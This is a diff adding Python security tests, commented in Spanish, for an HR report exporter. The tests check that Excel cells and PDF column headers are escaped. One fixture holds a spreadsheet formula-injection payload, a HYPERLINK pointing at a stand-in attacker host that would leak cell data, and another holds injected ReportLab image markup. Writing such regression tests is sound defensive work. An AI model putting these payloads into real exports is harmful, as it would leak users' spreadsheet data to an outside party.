@@ -118,3 +118,56 @@ def test_the_title_and_the_signature_are_escaped_too() -> None:
     )
 
     assert content.startswith(b"%PDF-")
+
+
+class _FiltersDescribedByAFormula:
+    """Filtros cuya descripción empieza por `=`.
+
+    Hoy `Filters.describe()` empieza con una fecha, así que esa celda no podría
+    ser fórmula ni sin defensa. La prueba no se apoya en ese accidente: el día que
+    la descripción cambie de orden —o que un filtro nuevo vaya delante— la defensa
+    tiene que seguir en su sitio.
+    """
+
+    def describe(self) -> str:
+        return '=HYPERLINK("https://atacante.example/?d="&B2,"Abrir")'
+
+
+@pytest.mark.security
+def test_the_filters_line_is_written_as_text_too() -> None:
+    """El encabezado del libro también se escribe, así que también se neutraliza."""
+    content = services.export_to_excel(
+        slug="documents", result=_result("Contrato"), filters=_FiltersDescribedByAFormula()
+    )
+
+    sheet = load_workbook(BytesIO(content)).active
+    formulas = [cell.value for row in sheet.iter_rows() for cell in row if cell.data_type == "f"]
+
+    assert not formulas, f"Excel tomaría esto por fórmula: {formulas}"
+
+
+@pytest.mark.security
+def test_the_pdf_escapes_the_column_headers() -> None:
+    """Los encabezados de la tabla pasan por el mismo escape que las celdas.
+
+    Hoy son literales traducidos y no hay dato que llegue ahí. La prueba fija la
+    regla antes de que exista la columna que sí venga de la base: por contraste,
+    el mismo marcado sin escapar hace reventar a ReportLab.
+    """
+    payload = '<img src="no-existe-12345.png" width="10" height="10"/>'
+    result = ReportResult(
+        columns=[Column("employee", payload)],
+        rows=[{"employee": "Ana Pérez"}],
+        totals={},
+    )
+
+    content, _truncated = build_pdf(
+        title="Reporte",
+        result=result,
+        filters_text="2025-03-03 — 2025-03-07",
+        generated_by="Ana Pérez",
+        generated_at="2026-09-27 10:00",
+        report_url="https://rrhh.example.com/reportes/documents/",
+    )
+
+    assert content.startswith(b"%PDF-")
